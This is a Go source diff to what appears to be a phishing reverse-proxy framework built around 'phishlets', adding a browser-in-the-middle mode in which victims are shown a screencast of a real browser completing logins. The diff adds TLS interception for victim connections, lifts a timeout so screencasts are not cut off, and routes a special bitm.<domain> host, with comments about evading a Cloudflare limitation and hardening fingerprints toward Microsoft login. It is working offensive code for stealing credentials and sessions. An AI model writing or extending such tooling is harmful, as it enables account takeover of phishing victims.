@@ -99,6 +99,7 @@ type HttpProxy struct {
 
 	dashboardHandler http.Handler // optional: dashboard virtual host handler
 	redirectsDir     string       // directory containing redirect page HTML files
+	bitm             *BitmManager // browser-in-the-middle sessions, nil until started
 }
 
 type ProxySession struct {
@@ -166,7 +167,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 	p.cookieName = strings.ToLower(GenRandomString(8))
 	p.sessions = make(map[string]*Session)
 	p.sids = make(map[string]int)
-
+	p.bitm = NewBitmManager(p)
 	p.Proxy.Verbose = false
 
 	// Harden the outbound TLS fingerprint towards origin sites (e.g. login.microsoftonline.com).
@@ -2554,6 +2555,36 @@ func (p *HttpProxy) httpsWorker() {
 				}
 			}
 
+			// Phishlets flagged bitm are driven in a real browser instead of
+			// proxied; the victim gets the shell page and a screencast. This runs
+			// before the active-hostname check because the direct transport host
+			// (bitm.<domain>) is not a phishlet host itself.
+			if p.bitm != nil {
+				if bpl := p.bitmPhishletFor(lowerHost); bpl != nil {
+					tlsCfg := &tls.Config{GetCertificate: p.crt_db.GetCertificate}
+					realTLS := tls.Server(tlsConn, tlsCfg)
+					if err := realTLS.Handshake(); err != nil {
+						return
+					}
+					// the 2 minute MITM deadline would cut a screencast short
+					_ = realTLS.SetDeadline(time.Time{})
+					l := newSingleConnListener(realTLS)
+					plCopy := bpl
+					srv := &http.Server{
+						Handler: http.HandlerFunc(func(w http.ResponseWriter, req *http.Request) {
+							p.bitm.ServeHTTP(w, req, plCopy)
+						}),
+						ConnState: func(_ net.Conn, state http.ConnState) {
+							if state == http.StateClosed || state == http.StateHijacked {
+								l.Close()
+							}
+						},
+					}
+					srv.Serve(l)
+					return
+				}
+			}
+
 			if !p.cfg.IsActiveHostname(hostname) {
 				log.Debug("hostname unsupported: %s", hostname)
 				return
@@ -2595,6 +2626,28 @@ func (p *HttpProxy) getPhishletByOrigHost(hostname string) *Phishlet {
 					return pl
 				}
 			}
+		}
+	}
+	return nil
+}
+
+// bitmPhishletFor resolves the phishlet that a bitm host belongs to. Besides the
+// phishlet's own hosts it accepts bitm.<domain>, the direct transport host used
+// for the browser socket (Cloudflare's HTTP/2 upgrade path drops the origin leg).
+func (p *HttpProxy) bitmPhishletFor(host string) *Phishlet {
+	if pl := p.getPhishletByPhishHost(host); pl != nil && pl.Bitm {
+		return pl
+	}
+	rest := strings.TrimPrefix(strings.ToLower(host), "bitm.")
+	if rest == host {
+		return nil
+	}
+	for site, pl := range p.cfg.phishlets {
+		if !pl.Bitm || !p.cfg.IsSiteEnabled(site) {
+			continue
+		}
+		if d, ok := p.cfg.GetSiteDomain(pl.Name); ok && strings.EqualFold(d, rest) {
+			return pl
 		}
 	}
 	return nil
